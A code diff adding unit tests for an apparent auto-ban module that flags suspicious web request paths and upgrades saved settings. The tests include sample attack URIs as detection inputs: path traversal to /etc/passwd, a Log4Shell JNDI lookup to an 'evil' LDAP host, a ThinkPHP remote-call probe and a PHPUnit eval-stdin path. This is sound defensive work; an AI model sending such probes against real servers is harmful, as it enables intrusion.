@@ -13,6 +13,13 @@ import { request } from "../lib/plus/http.js";
 import { cidrOverlap, ipInCidr, ipMatchesAny, isPrivateIp, normalizeIpOrCidr } from "../lib/plus/ip.js";
 import { parseExpected, parseHostPort } from "../lib/plus/monitor-utils.js";
 import { applyTemplates, buildEmail, render } from "../lib/plus/notification-template.js";
+import {
+	ADDED_SUSPICIOUS_V2,
+	DEFAULT_SUSPICIOUS,
+	DEFAULTS_VERSION,
+	matchesSuspicious,
+	upgradeSavedSettings,
+} from "../lib/plus/security-defaults.js";
 import { makeExclusionMatcher, sanitizeExclusions } from "../lib/plus/traffic-filter.js";
 import { parseDatagram } from "../lib/plus/traffic-parse.js";
 import utils from "../lib/utils.js";
@@ -326,5 +333,43 @@ describe("notification templates", () => {
 		assert.equal(out.type, "security.ban");
 		assert.deepEqual(applyTemplates({}, event), event);
 		assert.equal(applyTemplates({ title: "{{nope}}" }, event).title, event.title);
+	});
+});
+
+describe("auto-ban defaults", () => {
+	it("keeps the built-in patterns lowercase and unique", () => {
+		for (const p of DEFAULT_SUSPICIOUS) assert.equal(p, p.toLowerCase().trim(), p);
+		assert.equal(new Set(DEFAULT_SUSPICIOUS).size, DEFAULT_SUSPICIOUS.length);
+	});
+
+	it("matches raw and URL-decoded URIs, case-insensitively", () => {
+		const m = (uri) => matchesSuspicious(uri, DEFAULT_SUSPICIOUS);
+		assert.ok(m("/.ENV"));
+		assert.ok(m("/cgi-bin/%2e%2e/%2e%2e/etc/passwd"));
+		assert.ok(m("/?x=%24%7Bjndi:ldap://evil/a%7D"));
+		assert.ok(m("/index.php?s=/Index/%5Cthink%5Capp/invokefunction"));
+		assert.ok(m("/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php"));
+		assert.doesNotThrow(() => m("/%"), "a broken escape must not throw");
+		assert.ok(!m("/"));
+		assert.ok(!m("/api/orders?page=2"));
+		assert.ok(!m("/dashboard"));
+		assert.ok(!m("/static/app.js"));
+	});
+
+	it("upgrades settings saved by older versions once", () => {
+		assert.equal(upgradeSavedSettings({}), null, "never saved: the new defaults apply directly");
+		assert.equal(upgradeSavedSettings({ defaults_version: DEFAULTS_VERSION, ban_minutes: 60 }), null);
+
+		const old = upgradeSavedSettings({ ban_minutes: 60, suspicious_patterns: ["/.env", "/my-own"] });
+		assert.equal(old.defaults_version, DEFAULTS_VERSION);
+		assert.equal(old.ban_minutes, 1440);
+		assert.deepEqual(old.suspicious_patterns.slice(0, 2), ["/.env", "/my-own"]);
+		assert.ok(old.suspicious_patterns.includes("/.svn/"));
+		assert.ok(!old.suspicious_patterns.includes("/wp-login.php"), "a removed old default stays removed");
+		assert.equal(old.suspicious_patterns.length, 2 + ADDED_SUSPICIOUS_V2.length);
+
+		const custom = upgradeSavedSettings({ ban_minutes: 30, suspicious_patterns: ["/.svn/"] });
+		assert.equal(custom.ban_minutes, 30, "a ban length the user chose is kept");
+		assert.equal(custom.suspicious_patterns.filter((p) => p === "/.svn/").length, 1);
 	});
 });
